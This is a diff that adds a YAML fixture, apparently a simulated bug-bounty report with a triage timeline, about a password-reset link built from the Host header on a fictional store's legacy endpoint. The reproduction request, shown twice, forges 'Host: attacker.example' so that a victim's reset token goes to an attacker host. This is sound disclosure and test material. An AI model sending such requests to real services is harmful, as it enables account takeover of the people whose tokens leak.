@@ -1,0 +1,64 @@
+id: BRM-306
+title: "Password reset link built from the Host header (legacy v1 endpoint)"
+vulnerability_information: |
+  ## Summary
+  Password reset link built from the Host header (legacy v1 endpoint).
+
+  ## Steps to reproduce
+  ```
+  POST {{base_url}}/rest/user/reset-password
+  Host: attacker.example
+  {"email":"victim@bramble.example"}
+  ```
+
+  ## Observed
+  The victim receives a reset link pointing at attacker.example with a valid token.
+
+  ## Impact
+  One click by the victim hands the reset token to the attacker.
+
+  Tested with two accounts I own. Let me know if anything is unclear.
+impact: |
+  One click by the victim hands the reset token to the attacker.
+timeline:
+  - after: 3h
+    by: team
+    do: state
+    state: needs-more-info
+    message: "Thanks. We couldn't reproduce from the description — could you share the exact request and the response you got?"
+  - after: 2d
+    by: reporter
+    do: comment
+    message: |
+      Sorry about that, here is the exact request:
+
+      ```
+      POST {{base_url}}/rest/user/reset-password
+      Host: attacker.example
+      {"email":"victim@bramble.example"}
+      ```
+
+      I ran it again today with a fresh account and it still works.
+  - after: 4h
+    by: team
+    do: comment
+    internal: true
+    message: "Valid, high. Owner: storefront team."
+  - after: 30m
+    by: team
+    do: state
+    state: triaged
+    message: "Reproduced with the new details, thank you. Triaged."
+  - after: 10m
+    by: team
+    do: severity
+    rating: high
+  - after: 3d
+    by: team
+    do: state
+    state: resolved
+    message: Reset links are built from the configured base URL only.
+  - after: 1d
+    by: team
+    do: bounty
+    amount: 1500
